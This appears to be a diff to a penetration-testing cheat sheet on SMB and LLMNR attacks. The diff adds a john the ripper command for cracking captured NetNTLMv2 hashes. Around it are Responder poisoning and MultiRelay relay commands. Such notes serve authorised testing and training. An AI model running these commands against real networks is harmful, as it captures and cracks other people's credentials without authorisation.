@@ -149,6 +149,10 @@ If SMB signing is not mandatory, you can intercept user account authentication a
 ```
 responder -I eth0 -v     // do a NetBios LLMNR poisoning and grab the challenge response hashes
 ```
+The captured hashes can be reverted using tools like john the ripper or hashcat:
+```
+$ john --format=netntlmv2 (--wordlist=/usr/share/wordlists/rockyou.txt) <HASH_FILE>
+```
 Responder can also be configured to redirect user authentication. In `responder.conf`, set `SMB`,`HTTP` and `HTTPS` to `OFF` in the list of servers to start, then:
 ```
 python MultiRelay.py -t <TARGET_IP> -u ALL
